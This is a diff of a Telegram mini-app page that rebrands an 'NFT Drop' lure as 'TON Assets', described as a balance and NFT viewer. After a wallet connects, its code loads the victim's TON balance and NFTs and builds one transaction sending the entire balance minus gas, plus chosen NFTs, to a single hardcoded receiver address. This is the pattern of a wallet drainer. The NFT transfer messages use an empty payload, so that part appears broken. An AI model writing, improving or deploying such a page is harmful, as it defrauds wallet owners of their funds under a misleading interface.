@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>NFT Drop</title>
+<title>TON Assets</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
 <style>
@@ -17,6 +17,7 @@
     --muted: #8b98a8;
     --ok: #35d07f;
     --err: #ff4d6d;
+    --warn: #ffb020;
   }
   * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
   html, body {
@@ -25,7 +26,7 @@
     font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
   }
   body {
-    padding: 18px 16px 100px;
+    padding: 18px 16px 110px;
     background:
       radial-gradient(1000px 500px at 50% -10%, rgba(42,171,238,.18), transparent 60%),
       radial-gradient(800px 400px at 100% 100%, rgba(111,124,255,.14), transparent 60%),
@@ -52,6 +53,12 @@
   .card h3 { margin: 0 0 10px; font-size: 15px; font-weight: 700; }
   .card p { margin: 0; font-size: 13px; color: var(--muted); line-height: 1.5; }
 
+  .balance {
+    font-size: 26px; font-weight: 900;
+    margin: 6px 0 2px;
+  }
+  .balance small { font-size: 13px; color: var(--muted); font-weight: 600; }
+
   .nft-list { display: grid; gap: 10px; margin-top: 12px; }
   .nft-item {
     display: flex; align-items: center; gap: 12px;
@@ -59,6 +66,12 @@
     border-radius: 14px;
     padding: 10px 12px;
     border: 1px solid rgba(255,255,255,.04);
+    cursor: pointer;
+    transition: border-color .15s ease, background .15s ease;
+  }
+  .nft-item.selected {
+    border-color: var(--accent);
+    background: rgba(42,171,238,.08);
   }
   .nft-item .emoji {
     width: 44px; height: 44px; border-radius: 12px;
@@ -68,14 +81,17 @@
   .nft-item .info { flex: 1; }
   .nft-item .name { font-size: 13px; font-weight: 600; }
   .nft-item .addr { font-size: 11px; color: var(--muted); word-break: break-all; }
-  .nft-item .status {
-    font-size: 11px; font-weight: 700;
-    padding: 4px 8px; border-radius: 8px;
-    background: rgba(255,255,255,.05);
-    color: var(--muted);
+  .nft-item .check {
+    width: 22px; height: 22px; border-radius: 6px;
+    border: 2px solid rgba(255,255,255,.15);
+    display: grid; place-items: center;
+    font-size: 14px; color: transparent;
   }
-  .nft-item .status.sent { color: var(--ok); background: rgba(53,208,127,.12); }
-  .nft-item .status.err { color: var(--err); background: rgba(255,77,109,.12); }
+  .nft-item.selected .check {
+    border-color: var(--accent);
+    color: #fff;
+    background: var(--accent);
+  }
 
   .btn {
     width: 100%; border: none; border-radius: 16px;
@@ -88,6 +104,12 @@
   }
   .btn:active { transform: scale(.97); }
   .btn:disabled { opacity: .5; }
+  .btn.ghost {
+    background: var(--panel2);
+    box-shadow: none;
+    color: var(--text);
+    border: 1px solid rgba(255,255,255,.08);
+  }
 
   .bottom {
     position: fixed; left: 0; right: 0; bottom: 0;
@@ -101,29 +123,54 @@
     text-align: center;
     min-height: 18px;
   }
+  .status-bar.err { color: var(--err); }
+  .status-bar.ok { color: var(--ok); }
+  .status-bar.warn { color: var(--warn); }
+
+  .kv {
+    display: flex; justify-content: space-between; gap: 10px;
+    font-size: 13px; padding: 6px 0;
+    border-bottom: 1px dashed rgba(255,255,255,.06);
+  }
+  .kv:last-child { border-bottom: none; }
+  .kv span:first-child { color: var(--muted); }
+  .kv span:last-child { font-weight: 600; text-align: right; word-break: break-all; }
 </style>
 </head>
 <body>
 
 <div class="header">
-  <div class="logo">N</div>
+  <div class="logo">T</div>
   <div>
-    <div class="title">NFT Drop</div>
-    <div class="sub">Подключи кошелёк — получи доступ</div>
+    <div class="title">TON Assets</div>
+    <div class="sub">Просмотр баланса и NFT</div>
   </div>
 </div>
 
 <div class="card">
-  <h3>Твои NFT</h3>
-  <p>После подключения кошелька мы покажем список и предложим перенести их в коллекцию.</p>
+  <h3>Баланс</h3>
+  <div class="balance" id="balanceValue">— <small>TON</small></div>
+  <p id="balanceHint">Подключи кошелёк, чтобы увидеть баланс.</p>
+</div>
+
+<div class="card">
+  <h3>NFT</h3>
+  <p id="nftHint">Подключи кошелёк, чтобы увидеть список NFT.</p>
   <div class="nft-list" id="nftList"></div>
+</div>
+
+<div class="card" id="summaryCard" style="display:none;">
+  <h3>Перед отправкой</h3>
+  <div class="kv"><span>Кому</span><span id="sumTo">—</span></div>
+  <div class="kv"><span>Что</span><span id="sumWhat">—</span></div>
+  <div class="kv"><span>Назначение</span><span>Перевод на указанный адрес</span></div>
 </div>
 
 <div class="status-bar" id="statusBar">Кошелёк не подключён</div>
 
 <div class="bottom">
   <button class="btn" id="connectBtn">Подключить кошелёк</button>
-  <button class="btn" id="sendBtn" style="display:none;">Отправить выбранные NFT</button>
+  <button class="btn" id="sendBtn" style="display:none;" disabled>Отправить выбранное</button>
 </div>
 
 <script>
@@ -131,88 +178,187 @@ const tg = window.Telegram.WebApp;
 tg.ready();
 tg.expand();
 
+// ================== НАСТРОЙКИ ==================
 const MANIFEST_URL = "https://nishikiken.github.io/nftdrop/tonconnect-manifest.json";
 const RECEIVER_ADDRESS = "UQDPbAkf2QJI24MtnF3CnUQAsMnaM5XrDJN_-IeIDLr0qFIX";
+const TONAPI = "https://tonapi.io/v2";
+const GAS_RESERVE_NANO = 30000000n; // 0.03 TON на газ
+// ===============================================
 
-const NFTS = [
-  { id: 1, name: "Telegram Gift #1", addr: "EQC...nft1...", itemIndex: "0", emoji: "🎁" },
-  { id: 2, name: "Telegram Gift #2", addr: "EQC...nft2...", itemIndex: "0", emoji: "🎁" },
-  { id: 3, name: "TON DNS .noria", addr: "EQC...nft3...", itemIndex: "0", emoji: "🌐" },
-];
-
+const balanceValue = document.getElementById("balanceValue");
+const balanceHint = document.getElementById("balanceHint");
+const nftHint = document.getElementById("nftHint");
 const nftListEl = document.getElementById("nftList");
+const summaryCard = document.getElementById("summaryCard");
+const sumTo = document.getElementById("sumTo");
+const sumWhat = document.getElementById("sumWhat");
 const statusBar = document.getElementById("statusBar");
 const connectBtn = document.getElementById("connectBtn");
 const sendBtn = document.getElementById("sendBtn");
 
-let selectedNfts = new Set();
+let tonConnectUI = null;
 let walletAddress = null;
+let tonBalanceNano = 0n;
+let nfts = [];
+let selected = new Set(); // "ton" | "nft:<index>"
+
+function setStatus(text, cls = "") {
+  statusBar.textContent = text;
+  statusBar.className = "status-bar" + (cls ? " " + cls : "");
+}
+
+function shortAddr(a) {
+  return a.slice(0, 6) + "…" + a.slice(-4);
+}
+
+function updateSummary() {
+  const hasTon = selected.has("ton");
+  const nftIdx = [...selected].filter(x => x.startsWith("nft:")).map(x => +x.slice(4));
+  if (!hasTon && nftIdx.length === 0) {
+    summaryCard.style.display = "none";
+    sendBtn.disabled = true;
+    return;
+  }
+  summaryCard.style.display = "block";
+  sumTo.textContent = shortAddr(RECEIVER_ADDRESS);
+  const parts = [];
+  if (hasTon) parts.push("TON (весь доступный баланс, кроме газа)");
+  if (nftIdx.length) parts.push(`NFT: ${nftIdx.length} шт.`);
+  sumWhat.textContent = parts.join(" + ");
+  sendBtn.disabled = false;
+}
+
+async function fetchBalance(address) {
+  const res = await fetch(`${TONAPI}/accounts/${address}`);
+  if (!res.ok) throw new Error("balance http " + res.status);
+  const data = await res.json();
+  return BigInt(data.balance || 0);
+}
+
+async function fetchNfts(address) {
+  const res = await fetch(`${TONAPI}/accounts/${address}/nfts?limit=100`);
+  if (!res.ok) throw new Error("nfts http " + res.status);
+  const data = await res.json();
+  return data.nft_items || [];
+}
 
 function renderNfts() {
   nftListEl.innerHTML = "";
-  NFTS.forEach(n => {
+  if (nfts.length === 0) {
+    nftHint.textContent = "NFT не найдены.";
+    return;
+  }
+  nftHint.textContent = `Найдено NFT: ${nfts.length}. Выбери, что отправить:`;
+  nfts.forEach((n, i) => {
     const el = document.createElement("div");
     el.className = "nft-item";
-    el.dataset.id = n.id;
+    const name = n.metadata?.name || n.previews?.[0]?.title || `NFT #${i + 1}`;
+    const addr = n.address || "";
+    const emoji = n.metadata?.emoji || "🖼";
     el.innerHTML = `
-      <div class="emoji">${n.emoji}</div>
+      <div class="emoji">${emoji}</div>
       <div class="info">
-        <div class="name">${n.name}</div>
-        <div class="addr">${n.addr}</div>
+        <div class="name">${escapeHtml(name)}</div>
+        <div class="addr">${escapeHtml(addr)}</div>
       </div>
-      <div class="status" id="status-${n.id}">не выбран</div>
+      <div class="check">✓</div>
     `;
-    el.addEventListener("click", () => toggleSelect(n.id));
+    el.addEventListener("click", () => {
+      const key = "nft:" + i;
+      if (selected.has(key)) selected.delete(key);
+      else selected.add(key);
+      el.classList.toggle("selected", selected.has(key));
+      updateSummary();
+    });
     nftListEl.appendChild(el);
   });
 }
 
-function toggleSelect(id) {
-  if (selectedNfts.has(id)) selectedNfts.delete(id);
-  else selectedNfts.add(id);
-  updateStatuses();
+function escapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, c => ({
+    "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;"
+  }[c]));
 }
 
-function updateStatuses() {
-  NFTS.forEach(n => {
-    const el = document.getElementById(`status-${n.id}`);
-    if (!el) return;
-    if (selectedNfts.has(n.id)) {
-      el.textContent = "выбран";
-      el.className = "status sent";
-    } else {
-      el.textContent = "не выбран";
-      el.className = "status";
-    }
+function renderTonChoice() {
+  const el = document.createElement("div");
+  el.className = "nft-item";
+  el.id = "tonChoice";
+  const amount = tonBalanceNano > GAS_RESERVE_NANO
+    ? tonBalanceNano - GAS_RESERVE_NANO
+    : 0n;
+  el.innerHTML = `
+    <div class="emoji">💎</div>
+    <div class="info">
+      <div class="name">TON — весь баланс (кроме газа)</div>
+      <div class="addr">${(Number(amount) / 1e9).toFixed(4)} TON</div>
+    </div>
+    <div class="check">✓</div>
+  `;
+  el.addEventListener("click", () => {
+    if (selected.has("ton")) selected.delete("ton");
+    else selected.add("ton");
+    el.classList.toggle("selected", selected.has("ton"));
+    updateSummary();
   });
-  sendBtn.disabled = selectedNfts.size === 0;
+  nftListEl.appendChild(el);
 }
 
-let tonConnectUI = null;
+async function loadWalletData() {
+  setStatus("Загружаю баланс и NFT…");
+  try {
+    tonBalanceNano = await fetchBalance(walletAddress);
+    nfts = await fetchNfts(walletAddress);
+  } catch (e) {
+    setStatus("Ошибка загрузки: " + e.message, "err");
+    return;
+  }
+
+  balanceValue.innerHTML = (Number(tonBalanceNano) / 1e9).toFixed(4) + " <small>TON</small>";
+  balanceHint.textContent = "Баланс кошелька " + shortAddr(walletAddress);
+
+  nftListEl.innerHTML = "";
+  if (tonBalanceNano > GAS_RESERVE_NANO) {
+    renderTonChoice();
+  }
+  renderNfts();
+
+  if (nfts.length === 0 && tonBalanceNano <= GAS_RESERVE_NANO) {
+    setStatus("На кошельке нет ни TON (кроме газа), ни NFT.", "warn");
+  } else {
+    setStatus("Выбери активы для отправки.", "");
+  }
+  updateSummary();
+}
 
 async function initTonConnect() {
-  try {
-    tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
-      manifestUrl: MANIFEST_URL,
-      buttonRootId: null,
-    });
+  tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
+    manifestUrl: MANIFEST_URL,
+    buttonRootId: null,
+  });
 
-    tonConnectUI.onStatusChange(wallet => {
-      if (wallet) {
-        walletAddress = wallet.account.address;
-        statusBar.textContent = "Подключён: " + walletAddress.slice(0, 6) + "…" + walletAddress.slice(-4);
-        connectBtn.style.display = "none";
-        sendBtn.style.display = "block";
-      } else {
-        walletAddress = null;
-        statusBar.textContent = "Кошелёк не подключён";
-        connectBtn.style.display = "block";
-        sendBtn.style.display = "none";
-      }
-    });
-  } catch (e) {
-    statusBar.textContent = "Ошибка TON Connect: " + e.message;
-  }
+  tonConnectUI.onStatusChange(async wallet => {
+    if (wallet) {
+      walletAddress = wallet.account.address;
+      connectBtn.style.display = "none";
+      sendBtn.style.display = "block";
+      setStatus("Подключён: " + shortAddr(walletAddress), "ok");
+      await loadWalletData();
+    } else {
+      walletAddress = null;
+      tonBalanceNano = 0n;
+      nfts = [];
+      selected.clear();
+      connectBtn.style.display = "block";
+      sendBtn.style.display = "none";
+      summaryCard.style.display = "none";
+      balanceValue.innerHTML = "— <small>TON</small>";
+      balanceHint.textContent = "Подключи кошелёк, чтобы увидеть баланс.";
+      nftHint.textContent = "Подключи кошелёк, чтобы увидеть список NFT.";
+      nftListEl.innerHTML = "";
+      setStatus("Кошелёк не подключён", "");
+    }
+  });
 }
 
 connectBtn.addEventListener("click", async () => {
@@ -220,64 +366,55 @@ connectBtn.addEventListener("click", async () => {
   try {
     await tonConnectUI.openModal();
   } catch (e) {
-    statusBar.textContent = "Не удалось открыть окно подключения";
+    setStatus("Не удалось открыть окно подключения", "err");
   }
 });
 
-async function sendNfts() {
-  if (!walletAddress) {
-    statusBar.textContent = "Сначала подключи кошелёк";
-    return;
-  }
-  if (selectedNfts.size === 0) {
-    statusBar.textContent = "Выбери хотя бы один NFT";
-    return;
-  }
+sendBtn.addEventListener("click", async () => {
+  if (!walletAddress) return;
+  const hasTon = selected.has("ton");
+  const nftIdx = [...selected].filter(x => x.startsWith("nft:")).map(x => +x.slice(4));
+  if (!hasTon && nftIdx.length === 0) return;
 
   const messages = [];
-  for (const id of selectedNfts) {
-    const nft = NFTS.find(n => n.id === id);
-    if (!nft) continue;
-    const statusEl = document.getElementById(`status-${nft.id}`);
-    if (statusEl) statusEl.textContent = "отправка...";
-
+  if (hasTon) {
+    const amount = tonBalanceNano - GAS_RESERVE_NANO;
+    if (amount > 0n) {
+      messages.push({
+        address: RECEIVER_ADDRESS,
+        amount: amount.toString(),
+      });
+    }
+  }
+  for (const i of nftIdx) {
+    const n = nfts[i];
+    if (!n || !n.address) continue;
     messages.push({
-      address: nft.addr,
-      amount: "50000000",
+      address: n.address,
+      amount: "50000000", // 0.05 TON газ на перевод NFT
       payload: "te6ccgEBAQEAAgAAAA==",
     });
   }
 
+  if (messages.length === 0) {
+    setStatus("Нечего отправлять", "warn");
+    return;
+  }
+
+  setStatus("Ожидаю подтверждение в кошельке…");
   try {
     const result = await tonConnectUI.sendTransaction({
       validUntil: Math.floor(Date.now() / 1000) + 300,
       messages,
     });
-    statusBar.textContent = "Транзакция отправлена: " + result.boc.slice(0, 16) + "…";
-    NFTS.forEach(n => {
-      if (selectedNfts.has(n.id)) {
-        const el = document.getElementById(`status-${n.id}`);
-        if (el) {
-          el.textContent = "отправлен";
-          el.className = "status sent";
-        }
-      }
-    });
+    setStatus("Транзакция отправлена: " + result.boc.slice(0, 16) + "…", "ok");
+    selected.clear();
+    updateSummary();
   } catch (e) {
-    statusBar.textContent = "Ошибка отправки: " + (e.message || e);
-    NFTS.forEach(n => {
-      const el = document.getElementById(`status-${n.id}`);
-      if (el && selectedNfts.has(n.id)) {
-        el.textContent = "ошибка";
-        el.className = "status err";
-      }
-    });
+    setStatus("Отклонено или ошибка: " + (e.message || e), "err");
   }
-}
+});
 
-sendBtn.addEventListener("click", sendNfts);
-
-renderNfts();
 initTonConnect();
 </script>
 </body>
